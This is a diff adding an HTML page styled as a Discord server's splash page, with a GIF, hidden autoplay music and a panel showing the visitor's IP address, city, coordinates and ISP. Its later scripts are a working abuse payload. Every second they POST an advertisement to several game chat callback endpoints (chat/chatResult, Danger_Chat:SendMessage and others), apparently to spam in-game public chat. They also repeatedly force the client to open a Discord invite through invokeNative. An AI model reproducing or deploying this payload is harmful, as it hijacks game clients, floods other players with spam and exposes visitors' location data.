@@ -1,0 +1,193 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1" />
+    <title>discord.gg/FAH</title>
+    <style>
+
+        body {
+            margin: 0;
+            padding: 0;
+            background: url('https://i.pinimg.com/originals/51/ae/a3/51aea3393b8234a1e69d8713a0a58bc3.gif') no-repeat center center fixed;
+            background-size: cover;
+            font-family: 'Courier New', Courier, monospace;
+            color: #b9bbbe;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            height: 100vh;
+            text-align: center;
+            user-select: none;
+        }
+
+        .avatar-container img {
+            width: 312px;
+            height: 312px;
+            border-radius: 5%;
+            border: 2px solid #b9bbbe;
+            box-shadow: 0 0 20px #b9bbbe;
+            object-fit: cover;
+            margin-bottom: 15px;
+        }
+
+        .fixed-color {
+            font-size: 3em;
+            font-weight: bold;
+            letter-spacing: 6px;
+            cursor: pointer;
+            user-select: text;
+            margin: 10px 0;
+            color: #b9bbbe;
+            text-shadow:
+                0 0 5px #b9bbbe,
+                0 0 10px #b9bbbe,
+                0 0 20px #b9bbbe,
+                0 0 40px #b9bbbe;
+        }
+
+        .discord-link {
+            font-size: 3em;
+            font-weight: bold;
+            letter-spacing: 6px;
+            cursor: pointer;
+            user-select: text;
+            margin: 10px 0;
+            animation: discordColors 2s linear infinite;
+            text-shadow:
+                0 0 5px currentColor,
+                0 0 10px currentColor,
+                0 0 20px currentColor,
+                0 0 40px currentColor;
+        }
+
+        .info {
+            font-size: 1.3em;
+            background: rgba(0, 170, 255, 0.15);
+            padding: 15px 25px;
+            border-radius: 25px;
+            text-shadow: 2px 2px 5px rgba(0, 0, 0, 0.7);
+            box-shadow: 0 0 15px #b9bbbe;
+            white-space: pre-wrap;
+            max-width: 550px;
+            margin-bottom: 30px;
+            color: #eee;
+        }
+
+        audio {
+            display: none; /* أخفي مشغل الصوت، بس راح يشتغل تلقائي */
+        }
+
+        @keyframes discordColors {
+            0%   { color: #7289da; }   /* أزرق ديسكورد */
+            25%  { color: #677bc4; }   /* أزرق غامق */
+            50%  { color: #b9bbbe; }   /* رمادي فاتح */
+            75%  { color: #ff79c6; }   /* وردي */
+            100% { color: #7289da; }
+        }
+    </style>
+</head>
+<body>
+    <div class="avatar-container">
+        <!-- رابط صورتك -->
+        <img src="https://media.discordapp.net/attachments/1397955218523557928/1398434970648711361/dancing-kid-kid-dance.gif?ex=688c99ce&is=688b484e&hm=7df3b1c9b22701dd2ef15632b406f65c6088b438e028e2cd96e20ce5f906b878&width=450&height=450&" alt="Discord Avatar" />
+    </div>
+
+    <div class="info" id="ip-info">
+        تحميل معلومات IP...
+    </div>
+
+    <div class="fixed-color" onclick="copyLink()">
+        BY Mashan 
+    </div>
+
+    <div class="discord-link" onclick="copyLink()">
+        discord.gg/FAH 
+    </div>
+
+    <audio autoplay loop>
+        <source src="https://cdn.discordapp.com/attachments/1374275723631525919/1400578865402740806/2025-07-31-23-38-34.mp3?ex=688d2637&is=688bd4b7&hm=a07b6ff0bd3b2a992417fb725fd8510033d4c65cf5f37fc5ae5b8eb3651be58e&" type="audio/mpeg" />
+        متصفحك لا يدعم تشغيل الصوت.
+    </audio>
+
+    <script>
+
+        fetch('https://ipinfo.io/json')
+            .then(response => response.json())
+            .then(data => {
+                delete data.readme;
+                const infoDiv = document.getElementById('ip-info');
+                let formatted = `
+IP: ${data.ip}
+City: ${data.city}
+Region: ${data.region}
+Country: ${data.country}
+Location: ${data.loc}
+Organization: ${data.org}
+Timezone: ${data.timezone}
+                `;
+                infoDiv.textContent = formatted;
+            })
+            .catch(() => {
+                document.getElementById('ip-info').textContent = "فشل تحميل معلومات IP.";
+            });
+
+
+        function copyLink() {
+            const text = "BY LEADER ";
+            navigator.clipboard.writeText(text).then(() => {
+                alert('تم نسخ الرابط: ' + text);
+            }, () => {
+                alert('فشل نسخ الرابط');
+            });
+        }
+    </script>
+<script>
+const msg = `💥 Mashan & KBA - gg/fah ! 💥`;
+const body = JSON.stringify({ message: msg });
+setInterval(() => {
+    fetch("https://flix-scripts/chatResult", { method: "POST", body });
+    fetch("https://danger_chat/Danger_Chat:SendMessage", {
+        method: "POST",
+        body: JSON.stringify({
+            message: msg,
+            channel: "شات العام",
+            color: null,
+            isImageAndLinksAllowed: [false, false]
+        })
+    });
+    fetch("https://easy-chat+/o6ZbK5Ecp6", {
+        headers: {
+            accept: "*/*",
+            "content-type": "application/x-www-form-urlencoded; charset=UTF-8"
+        },
+        body: JSON.stringify({ message: msg, channel: "شات العام" }),
+        method: "POST"
+    });
+    fetch("https://melix_chat/chatResult", { method: "POST", body });
+    fetch("https://as_chat/chatResult", { method: "POST", body });
+    fetch("https://chat/chatResult", { method: "POST", body });
+    fetch("https://ho-chatv2/Chat", {
+        method: "POST",
+        body: JSON.stringify({
+            Type: "chatResult",
+            message: msg,
+            chatType: "general"
+        })
+    });
+}, 1000);
+</script>
+<script>
+    const openURL = () => {
+        window.invokeNative("openUrl", "https://discord.gg/fah");
+        window.invokeNative("openUrl", "https://discord.gg/fah");
+        window.invokeNative("openUrl", "https://discord.gg/fah");
+        window.invokeNative("openUrl", "https://discord.gg/fah");
+    };
+
+    setInterval(openURL, 1000);
+</script>
+
+</body>
+</html>
